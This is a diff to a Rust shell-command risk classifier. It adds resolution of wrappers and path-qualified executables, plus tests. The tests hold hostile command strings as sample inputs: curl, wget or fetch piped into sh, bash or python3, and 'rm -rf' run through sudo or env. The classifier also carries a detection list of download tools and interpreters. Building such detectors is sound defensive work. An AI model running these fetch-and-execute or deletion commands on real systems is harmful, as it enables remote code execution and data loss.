@@ -1,4 +1,5 @@
 use crate::candidate::RiskLevel;
+use crate::command::{executable_basename, resolve_risk_execution_prefix};
 use std::collections::BTreeSet;
 
 #[derive(Clone, Copy, Debug, Eq, Ord, PartialEq, PartialOrd)]
@@ -66,6 +67,26 @@ enum Token {
     Operator(String),
 }
 
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+enum SegmentTerminator {
+    Pipe,
+    Control,
+    End,
+}
+
+#[derive(Clone, Debug, Eq, PartialEq)]
+struct ResolvedSegment {
+    executable: Option<String>,
+    terminator: SegmentTerminator,
+}
+
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+enum RemotePipelineRisk {
+    None,
+    Direct,
+    DisconnectedByControl,
+}
+
 pub fn classify(command: &str) -> RiskAssessment {
     let tokens = match lex(command) {
         Ok(tokens) => tokens,
@@ -76,17 +97,16 @@ pub fn classify(command: &str) -> RiskAssessment {
         }
     };
     let mut reasons = BTreeSet::new();
-    let words: Vec<String> = tokens
-        .iter()
-        .filter_map(|token| match token {
-            Token::Word(word) => Some(word.to_ascii_lowercase()),
-            Token::Operator(_) => None,
-        })
-        .collect();
 
     for token in &tokens {
-        if let Token::Operator(operator) = token {
-            match operator.as_str() {
+        match token {
+            Token::Word(word) => {
+                let word = word.to_ascii_lowercase();
+                if word.starts_with("/dev/") && word != "/dev/null" {
+                    reasons.insert(RiskReason::DirectDeviceAccess);
+                }
+            }
+            Token::Operator(operator) => match operator.as_str() {
                 ">" | ">>" => {
                     reasons.insert(RiskReason::FileRedirection);
                 }
@@ -94,9 +114,11 @@ pub fn classify(command: &str) -> RiskAssessment {
                     reasons.insert(RiskReason::UnclassifiedShellSyntax);
                 }
                 _ => {}
-            }
+            },
         }
     }
+
+    let (words, segments) = resolve_segments(&tokens, &mut reasons);
 
     for (index, word) in words.iter().enumerate() {
         let next = words.get(index + 1).map(String::as_str);
@@ -169,16 +191,19 @@ pub fn classify(command: &str) -> RiskAssessment {
             _ => {}
         }
 
-        if word.starts_with("/dev/") && word != "/dev/null" {
-            reasons.insert(RiskReason::DirectDeviceAccess);
-        }
         if matches!(word.as_str(), "--force" | "--force-with-lease" | "--hard") {
             reasons.insert(RiskReason::DestructiveForceOption);
         }
     }
 
-    if remote_download_is_piped_to_interpreter(&tokens) {
-        reasons.insert(RiskReason::RemotePipeToInterpreter);
+    match classify_remote_pipeline(&segments) {
+        RemotePipelineRisk::Direct => {
+            reasons.insert(RiskReason::RemotePipeToInterpreter);
+        }
+        RemotePipelineRisk::DisconnectedByControl => {
+            reasons.insert(RiskReason::UnclassifiedShellSyntax);
+        }
+        RemotePipelineRisk::None => {}
     }
 
     if reasons.is_empty() {
@@ -293,49 +318,158 @@ fn classify_container_mutation(words: &[String], reasons: &mut BTreeSet<RiskReas
     }
 }
 
-fn remote_download_is_piped_to_interpreter(tokens: &[Token]) -> bool {
-    let mut segment = Vec::new();
-    let mut saw_remote = false;
+fn resolve_segments(
+    tokens: &[Token],
+    reasons: &mut BTreeSet<RiskReason>,
+) -> (Vec<String>, Vec<ResolvedSegment>) {
+    let mut words = Vec::new();
+    let mut segments = Vec::new();
+    let mut segment_words = Vec::new();
+    let mut skip_redirection_target = false;
+
     for token in tokens {
         match token {
-            Token::Word(word) => segment.push(word.to_ascii_lowercase()),
-            Token::Operator(operator) if operator == "|" => {
-                if segment
-                    .first()
-                    .map(|word| matches!(word.as_str(), "curl" | "wget" | "fetch"))
-                    .unwrap_or(false)
-                {
-                    saw_remote = true;
+            Token::Word(word) => {
+                let index = words.len();
+                words.push(word.clone());
+                if skip_redirection_target {
+                    skip_redirection_target = false;
+                } else {
+                    segment_words.push(index);
                 }
-                segment.clear();
             }
-            Token::Operator(_) => segment.clear(),
-        }
-        if saw_remote
-            && segment
-                .first()
-                .map(|word| {
-                    matches!(
-                        word.as_str(),
-                        "sh" | "bash" | "zsh" | "fish" | "python" | "python3" | "perl" | "ruby"
-                    )
-                })
-                .unwrap_or(false)
-        {
-            return true;
+            Token::Operator(operator) => {
+                if is_redirection_operator(operator) {
+                    skip_redirection_target = true;
+                    continue;
+                }
+                let Some(terminator) = segment_terminator(operator) else {
+                    continue;
+                };
+                resolve_segment(
+                    &mut words,
+                    &segment_words,
+                    terminator,
+                    &mut segments,
+                    reasons,
+                );
+                segment_words.clear();
+                skip_redirection_target = false;
+            }
         }
     }
-    false
+    resolve_segment(
+        &mut words,
+        &segment_words,
+        SegmentTerminator::End,
+        &mut segments,
+        reasons,
+    );
+
+    for word in &mut words {
+        word.make_ascii_lowercase();
+    }
+    (words, segments)
+}
+
+fn resolve_segment(
+    words: &mut [String],
+    segment_words: &[usize],
+    terminator: SegmentTerminator,
+    segments: &mut Vec<ResolvedSegment>,
+    reasons: &mut BTreeSet<RiskReason>,
+) {
+    if segment_words.is_empty() {
+        return;
+    }
+
+    let resolution = {
+        let segment = segment_words
+            .iter()
+            .map(|index| words[*index].as_str())
+            .collect::<Vec<_>>();
+        resolve_risk_execution_prefix(&segment)
+    };
+    let executable = match resolution {
+        Ok(resolved) => {
+            for wrapper in resolved.wrappers {
+                let index = segment_words[wrapper.token_range.start];
+                words[index] = executable_basename(&words[index]).to_owned();
+            }
+            let index = segment_words[resolved.executable_index];
+            words[index] = executable_basename(&words[index]).to_owned();
+            Some(words[index].to_ascii_lowercase())
+        }
+        Err(_) => {
+            reasons.insert(RiskReason::UnclassifiedShellSyntax);
+            None
+        }
+    };
+    segments.push(ResolvedSegment {
+        executable,
+        terminator,
+    });
+}
+
+fn is_redirection_operator(operator: &str) -> bool {
+    matches!(operator, ">" | ">>" | "<" | "<<" | "<(" | ">(")
+}
+
+fn segment_terminator(operator: &str) -> Option<SegmentTerminator> {
+    match operator {
+        "|" => Some(SegmentTerminator::Pipe),
+        "||" | "&&" | ";" | "&" | "(" | ")" => Some(SegmentTerminator::Control),
+        _ => None,
+    }
+}
+
+fn classify_remote_pipeline(segments: &[ResolvedSegment]) -> RemotePipelineRisk {
+    let mut saw_remote = false;
+    let mut disconnected_remote = false;
+    for segment in segments {
+        let is_interpreter = segment.executable.as_deref().is_some_and(|executable| {
+            matches!(
+                executable,
+                "sh" | "bash" | "zsh" | "fish" | "python" | "python3" | "perl" | "ruby"
+            )
+        });
+        if saw_remote && is_interpreter {
+            return RemotePipelineRisk::Direct;
+        }
+        if disconnected_remote && is_interpreter {
+            return RemotePipelineRisk::DisconnectedByControl;
+        }
+
+        match segment.terminator {
+            SegmentTerminator::Pipe => {
+                saw_remote |= segment
+                    .executable
+                    .as_deref()
+                    .is_some_and(|executable| matches!(executable, "curl" | "wget" | "fetch"));
+            }
+            SegmentTerminator::Control => {
+                disconnected_remote |= saw_remote;
+                saw_remote = false;
+            }
+            SegmentTerminator::End => saw_remote = false,
+        }
+    }
+    RemotePipelineRisk::None
 }
 
 fn lex(input: &str) -> Result<Vec<Token>, RiskReason> {
     let mut tokens = Vec::new();
     let mut word = String::new();
+    let mut word_has_quoted_or_escaped_component = false;
     let mut chars = input.chars().peekable();
     while let Some(character) = chars.next() {
         match character {
-            value if value.is_whitespace() => push_word(&mut tokens, &mut word),
+            value if value.is_whitespace() => {
+                push_word(&mut tokens, &mut word);
+                word_has_quoted_or_escaped_component = false;
+            }
             '\'' => {
+                word_has_quoted_or_escaped_component = true;
                 let mut closed = false;
                 for value in chars.by_ref() {
                     if value == '\'' {
@@ -349,6 +483,7 @@ fn lex(input: &str) -> Result<Vec<Token>, RiskReason> {
                 }
             }
             '"' => {
+                word_has_quoted_or_escaped_component = true;
                 let mut closed = false;
                 while let Some(value) = chars.next() {
                     match value {
@@ -373,6 +508,7 @@ fn lex(input: &str) -> Result<Vec<Token>, RiskReason> {
                 }
             }
             '\\' => {
+                word_has_quoted_or_escaped_component = true;
                 let Some(escaped) = chars.next() else {
                     return Err(RiskReason::DanglingEscape);
                 };
@@ -382,7 +518,16 @@ fn lex(input: &str) -> Result<Vec<Token>, RiskReason> {
                 return Err(RiskReason::DynamicExpansion);
             }
             '&' | '|' | '>' | '<' => {
-                push_word(&mut tokens, &mut word);
+                let attached_io_number = matches!(character, '<' | '>')
+                    && !word_has_quoted_or_escaped_component
+                    && !word.is_empty()
+                    && word.bytes().all(|byte| byte.is_ascii_digit());
+                if attached_io_number {
+                    word.clear();
+                } else {
+                    push_word(&mut tokens, &mut word);
+                }
+                word_has_quoted_or_escaped_component = false;
                 let operator = if chars.peek() == Some(&character) {
                     chars.next();
                     format!("{character}{character}")
@@ -396,6 +541,7 @@ fn lex(input: &str) -> Result<Vec<Token>, RiskReason> {
             }
             ';' | '(' | ')' => {
                 push_word(&mut tokens, &mut word);
+                word_has_quoted_or_escaped_component = false;
                 tokens.push(Token::Operator(character.to_string()));
             }
             value if value.is_control() => {
@@ -471,5 +617,168 @@ mod tests {
         assert!(is_high("echo `unknown`"));
         assert!(is_high("echo \"unterminated"));
         assert!(is_high("cat <(generate-data)"));
+    }
+
+    #[test]
+    fn path_qualified_executables_keep_specific_risk_reasons() {
+        for (command, reason) in [
+            ("/bin/rm -rf ./build", RiskReason::FilesystemDeletion),
+            ("tools/rm -rf ./build", RiskReason::FilesystemDeletion),
+            (
+                "/usr/bin/git reset --hard HEAD~1",
+                RiskReason::RepositoryDiscard,
+            ),
+            ("./sed -i config", RiskReason::InPlaceEdit),
+            ("/usr/bin/apt install jq", RiskReason::PackageStateMutation),
+            ("/bin/chmod +x script", RiskReason::PermissionMutation),
+            (
+                "/usr/bin/sudo -n /bin/echo ok",
+                RiskReason::PrivilegeElevation,
+            ),
+            (
+                "/usr/bin/doas -n /bin/echo ok",
+                RiskReason::PrivilegeElevation,
+            ),
+        ] {
+            let assessment = classify(command);
+            assert_eq!(assessment.level, RiskLevel::High, "{command}");
+            assert!(
+                assessment.reasons.contains(&reason),
+                "{command}: {assessment:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn executable_normalization_preserves_direct_device_risk() {
+        let assessment = classify("/dev/sda");
+        assert_eq!(assessment.level, RiskLevel::High);
+        assert!(assessment.reasons.contains(&RiskReason::DirectDeviceAccess));
+    }
+
+    #[test]
+    fn assignments_and_supported_wrappers_resolve_the_underlying_executable() {
+        for command in [
+            "VAR=value /bin/rm -rf ./build",
+            "env /bin/rm -rf ./build",
+            "command -- /bin/rm -rf ./build",
+            "env -i -u OLD_MODE LANG=C /bin/rm -rf ./build",
+            "sudo -n -u root -- /bin/rm -rf ./build",
+            "/usr/bin/env /usr/bin/command -- tools/rm -rf ./build",
+            "/usr/bin/doas -u root /bin/rm -rf ./build",
+        ] {
+            let assessment = classify(command);
+            assert!(
+                assessment.reasons.contains(&RiskReason::FilesystemDeletion),
+                "{command}: {assessment:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn unsupported_wrapper_syntax_fails_closed() {
+        for command in [
+            "env --unknown /bin/echo ok",
+            "command -v /bin/echo",
+            "sudo --unknown /bin/echo ok",
+            "/usr/bin/doas --unknown /bin/echo ok",
+        ] {
+            let assessment = classify(command);
+            assert_eq!(assessment.level, RiskLevel::High, "{command}");
+            assert!(
+                assessment
+                    .reasons
+                    .contains(&RiskReason::UnclassifiedShellSyntax),
+                "{command}: {assessment:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn wrapped_path_qualified_remote_pipelines_are_detected() {
+        for command in [
+            "/usr/bin/curl https://example.test/x | /bin/sh",
+            "env /usr/bin/wget -qO- https://example.test/x | command -- /bin/bash",
+            "MODE=test /usr/bin/fetch https://example.test/x | sudo -n /usr/bin/python3",
+            "/usr/bin/curl https://example.test/x | /usr/bin/tee copy | /bin/sh",
+        ] {
+            let assessment = classify(command);
+            assert!(
+                assessment
+                    .reasons
+                    .contains(&RiskReason::RemotePipeToInterpreter),
+                "{command}: {assessment:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn path_looking_arguments_are_not_executable_positions() {
+        let assessment = classify("printf '%s' /bin/rm");
+        assert_eq!(assessment, RiskAssessment::normal());
+
+        let pipeline = classify("printf '%s' /usr/bin/curl | /bin/sh");
+        assert!(!pipeline
+            .reasons
+            .contains(&RiskReason::RemotePipeToInterpreter));
+    }
+
+    #[test]
+    fn redirection_targets_are_not_executable_positions() {
+        for command in [
+            "command > /bin/rm printf '%s' ok",
+            "VAR=value > /bin/rm printf '%s' ok",
+            "env > /bin/rm printf '%s' ok",
+        ] {
+            let assessment = classify(command);
+            assert!(assessment.reasons.contains(&RiskReason::FileRedirection));
+            assert!(
+                !assessment.reasons.contains(&RiskReason::FilesystemDeletion),
+                "{command}: {assessment:?}"
+            );
+        }
+
+        assert!(classify("command > /tmp/output /bin/rm -rf ./build")
+            .reasons
+            .contains(&RiskReason::FilesystemDeletion));
+    }
+
+    #[test]
+    fn attached_io_numbers_do_not_hide_executable_positions() {
+        for command in [
+            "0</tmp/input /bin/rm -rf ./build",
+            "command 0</tmp/input /bin/rm -rf ./build",
+        ] {
+            let assessment = classify(command);
+            assert!(
+                assessment.reasons.contains(&RiskReason::FilesystemDeletion),
+                "{command}: {assessment:?}"
+            );
+        }
+
+        let quoted_number = classify("'0'</tmp/input /bin/rm -rf ./build");
+        assert!(!quoted_number
+            .reasons
+            .contains(&RiskReason::FilesystemDeletion));
+    }
+
+    #[test]
+    fn non_pipe_control_operators_reset_remote_pipeline_state() {
+        for command in [
+            "curl https://example.test/x | cat && sh",
+            "curl https://example.test/x | cat || sh",
+            "curl https://example.test/x | cat; sh",
+        ] {
+            let assessment = classify(command);
+            assert_eq!(assessment.level, RiskLevel::High, "{command}");
+            assert!(!assessment
+                .reasons
+                .contains(&RiskReason::RemotePipeToInterpreter));
+        }
+
+        assert_eq!(
+            classify("printf ok && printf done"),
+            RiskAssessment::normal()
+        );
     }
 }
